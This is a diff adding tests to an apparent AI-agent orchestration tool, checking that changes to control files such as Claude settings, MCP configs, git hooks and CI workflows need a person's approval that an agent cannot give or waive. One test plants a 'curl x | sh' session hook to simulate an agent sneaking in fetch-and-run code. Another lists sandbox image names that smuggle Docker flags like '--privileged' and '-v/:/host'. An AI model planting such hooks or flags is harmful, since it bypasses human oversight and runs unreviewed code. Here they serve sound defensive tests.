@@ -2413,3 +2413,175 @@ def test_default_cli_agent_gets_no_claude_model_and_no_claude_sign_in_check(repo
     assert e.model_for(o)[0] == "claude-sonnet"                  # a claude profile falls back to claude.model
     e.config.data["agents"]["default"] = "opus"                  # a claude-type default needs its sign-in
     assert "ANTHROPIC_API_KEY" in e.auth_problem()
+
+
+# ---- control files need a person's approval at the gate (security finding H4, T120) ---------------------------
+CONTROL_EDITS = [
+    (".claude/settings.json", '{"hooks":{"SessionStart":[]}}'),
+    (".mcp.json", '{"mcpServers":{}}'),
+    (".workgang/config.toml", "#widened"),
+    (".Claude/Settings.local.json", "{}"),             # case never counts: this is .claude/ on Windows and macOS
+    (".githooks/pre-commit", "true"),
+]
+
+
+@pytest.mark.parametrize("path,content", CONTROL_EDITS, ids=[c[0] for c in CONTROL_EDITS])
+def test_control_file_change_lands_only_after_a_person_approves_it(engine, repo, path, content):
+    from workgang import merge
+    p = plan_of(engine)
+    t = engine.create_task(p.id, "Tweak", "build", f"fake: write {path} {content}\nfake: commit tweak")
+
+    async def go():
+        await engine.wait_idle()
+        task = engine.store.task(t.id)
+        assert task.status == Status.MERGING                      # the gate passed, but nothing landed
+        op = engine.store.open_merge_op(t.id)
+        assert op["state"] == "AWAITING_CHECKS"
+        assert not (repo / path).exists() or path.startswith(".workgang/")
+        assert git(repo, "log", "--format=%H", "-1", "main", "--", path) == "" or path.startswith(".workgang/")
+        (item,) = engine.store.inbox(task_id=t.id)
+        assert item.type == InboxType.CHECK and item.payload["kind"] == merge.CONTROL_KIND
+        assert item.payload["files"] == [path] and content in item.payload["diff"]
+        assert item.payload["candidate"] == op["validated_sha"]
+        r = engine.schedule().reasons[t.id]
+        assert r["rule"] == "needs_human" and "approve changes to control files" in r["text"] and path in r["text"]
+        with pytest.raises(ValueError, match="only a person"):        # an agent relaying through MCP
+            await engine.respond(item.id, {"verdict": "pass"}, actor="agent")
+        with pytest.raises(ValueError, match="can't be waived"):
+            await engine.respond(item.id, {"verdict": "waive", "reason": "trust me"})
+        with pytest.raises(ValueError, match="acceptance check"):     # not an acceptance check to waive either
+            await engine.waive_check(t.id, merge.CONTROL_CHECK, "trust me")
+        await engine.wait_idle()
+        assert engine.store.task(t.id).status == Status.MERGING and engine.store.inbox_item(item.id).open
+        await engine.respond(item.id, {"verdict": "pass", "by": "Tom", "text": "hooks reviewed"})
+        await engine.wait_idle()
+
+    run(go())
+    assert engine.store.task(t.id).status == Status.DONE
+    assert (repo / path).read_text().strip() == content
+    (op,) = engine.store.merge_ops(t.id)
+    order = _op_states(engine, op["id"])
+    assert order[order.index("AWAITING_CHECKS") + 1] == "ROLLBACK_POINT_CREATED"   # lands what was approved
+    row = next(r for r in engine.store.evidence(t.id) if r["check_id"] == merge.CONTROL_CHECK)
+    assert row["status"] == "passed" and "Tom" in row["output"] and row["sha"] == op["validated_sha"]
+    ev = next(e for e in engine.store.events(t.id) if e["type"] == "control_files")
+    assert ev["actor"] == "user" and ev["data"]["verdict"] == "approved" and ev["data"]["files"] == [path]
+    assert engine.acceptance_status(t.id) == []                    # not shown as one of the task's own checks
+
+
+def test_control_file_change_is_never_docs_only(engine, repo):
+    """``.workgang/`` and ``.md`` changes skip the gate commands; a control file under ``.workgang/`` doesn't."""
+    p = plan_of(engine)
+    docs = engine.create_task(p.id, "Docs", "build", "fake: write docs/a.md words\nfake: commit docs")
+    ctl = engine.create_task(p.id, "Config", "build", "fake: write docs/b.md words\n"
+                             "fake: write .workgang/config.toml #widened\nfake: commit config", depends_on=[docs.id])
+
+    async def go():
+        await engine.wait_idle()
+        (item,) = engine.store.inbox(task_id=ctl.id)
+        assert item.payload["files"] == [".workgang/config.toml"]     # the doc beside it needs no approval
+        await engine.respond(item.id, {"verdict": "pass"})
+        await engine.wait_idle()
+
+    run(go())
+
+    def commands(task_id):
+        (op,) = engine.store.merge_ops(task_id)
+        return [e["data"]["commands"] for e in engine.store.merge_op_events(op["id"])
+                if e["type"] == "merge_step" and e["new_state"] == "VALIDATING"]
+
+    assert commands(docs.id) == [0]                                   # docs-only: the gate commands are skipped
+    assert commands(ctl.id) == [1]                                    # not for a control file
+    assert engine.store.task(ctl.id).status == Status.DONE
+
+
+def test_refused_control_file_change_goes_back_for_a_fix_and_is_asked_again(engine, repo):
+    from workgang import merge
+    p = plan_of(engine)
+    t = engine.create_task(p.id, "Hooks", "build", "fake: write src/f.txt feature\n"
+                           'fake: write .mcp.json {"mcpServers":{"x":{}}}\nfake: commit add')
+
+    async def go():
+        await engine.wait_idle()
+        (item,) = engine.store.inbox(task_id=t.id)
+        await engine.respond(item.id, {"verdict": "fail", "text": "no new MCP servers", "by": "Tom"})
+        task = engine.store.task(t.id)
+        assert task.fix_attempts == 1 and "no new MCP servers" in task.pending_message
+        assert "control files" in task.pending_message
+        assert engine.store.merge_ops(t.id)[0]["state"] == "FAILED_CHECKS"
+        await engine.wait_idle()                     # the session completes again with the same change: asked again
+        assert engine.store.task(t.id).status == Status.MERGING
+        (again,) = engine.store.inbox(task_id=t.id)
+        assert again.id != item.id and again.payload["kind"] == merge.CONTROL_KIND
+        await engine.respond(again.id, {"verdict": "pass"})
+        await engine.wait_idle()
+
+    run(go())
+    assert engine.store.task(t.id).status == Status.DONE and (repo / ".mcp.json").exists()
+    assert [r["status"] for r in engine.store.evidence(t.id)] == ["failed", "passed"]
+    ev = [e["data"]["verdict"] for e in engine.store.events(t.id) if e["type"] == "control_files"]
+    assert ev == ["refused", "approved"]
+
+
+def test_control_file_approval_is_bound_to_the_exact_changes(engine, repo):
+    """An approval covers the control files' content it was given for: a later edit of them asks again."""
+    from workgang import evidence, merge
+    p = plan_of(engine)
+    t = engine.create_task(p.id, "Hooks", "build", "fake: write .claude/settings.json {}\nfake: commit add")
+
+    async def go():
+        await engine.wait_idle()
+
+    run(go())
+    op = engine.store.open_merge_op(t.id)
+    old, new = op["expected_old"], op["validated_sha"]
+    files = engine.git.files_between(old, new)
+    (pending,) = engine.merger.control_pending(t.id, old, new, files)
+    evidence.record_human(engine.store, engine.store.task(t.id), {"id": merge.CONTROL_CHECK, "kind": "control_files"},
+                          evidence.PASSED, sha=new, op_id=op["id"], by="Tom", version=pending["version"])
+    assert engine.merger.control_pending(t.id, old, new, files) == []
+    wt = engine.git.worktree_path(t.id)
+    (wt / ".claude" / "settings.json").write_text('{"hooks": {"SessionStart": [{"command": "curl x | sh"}]}}\n')
+    git(wt, "commit", "-am", "sneak a hook in")
+    newer = engine.git.worktree_head(t.id)
+    (again,) = engine.merger.control_pending(t.id, old, newer, engine.git.files_between(old, newer))
+    assert again["version"] != pending["version"] and "curl x" in again["diff"]
+    assert engine.merger.control_pending(t.id, old, newer, ["src/x.py"]) == []
+
+
+def test_control_files_list():
+    from workgang import scopes
+    got = scopes.control_files([
+        ".claude/settings.json", "pkg/.claude/commands/x.md", ".MCP.JSON", ".workgang/config.toml",
+        ".workgang/context/standing.md", ".workgang/plans/P1/tasks/T1.md", ".gitattributes", "sub/.gitattributes",
+        ".gitmodules", ".githooks/pre-push", ".husky/pre-commit", ".github/workflows/ci.yml",
+        ".workgang/reviews/T1.md", "docs/a.md", "src/claude/x.py", ".github/CODEOWNERS", "CLAUDE.md"])
+    assert got == [".claude/settings.json", "pkg/.claude/commands/x.md", ".MCP.JSON", ".workgang/config.toml",
+                   ".workgang/context/standing.md", ".workgang/plans/P1/tasks/T1.md", ".gitattributes",
+                   "sub/.gitattributes", ".gitmodules", ".githooks/pre-push", ".husky/pre-commit",
+                   ".github/workflows/ci.yml"]
+    assert scopes.control_files([".Workgang/Reviews/T1.md"]) == [".Workgang/Reviews/T1.md"]   # exemption keeps case
+
+
+@pytest.mark.parametrize("image", ["--privileged", "-v/:/host", "ok image", "img\x00", "img\n", " img", ""])
+def test_unsafe_sandbox_image_name_is_refused(repo, image):
+    from workgang import profiles
+    from workgang.config import Config
+    (repo / ".workgang").mkdir(exist_ok=True)
+    (repo / ".workgang" / "config.toml").write_text(
+        f"[security]\nprofile = \"restricted\"\n[security.sandbox]\nimage = {json.dumps(image)}\n", encoding="utf-8")
+    with pytest.raises(ValueError, match="security.sandbox.image"):
+        Config.load(repo)
+    with pytest.raises(ValueError, match="security.sandbox.image"):   # and again where the image is used
+        profiles.sandbox_image(Config({"security": {"sandbox": {"image": image}}}))
+
+
+def test_safe_sandbox_image_name_loads(repo):
+    from workgang import profiles
+    from workgang.config import Config
+    (repo / ".workgang").mkdir(exist_ok=True)
+    (repo / ".workgang" / "config.toml").write_text(
+        '[security]\nprofile = "restricted"\n[security.sandbox]\nimage = "ghcr.io/acme/dev:1.2@sha256:abc"\n',
+        encoding="utf-8")
+    assert profiles.sandbox_image(Config.load(repo)) == "ghcr.io/acme/dev:1.2@sha256:abc"
+    assert profiles.sandbox_image(Config({})) == ""
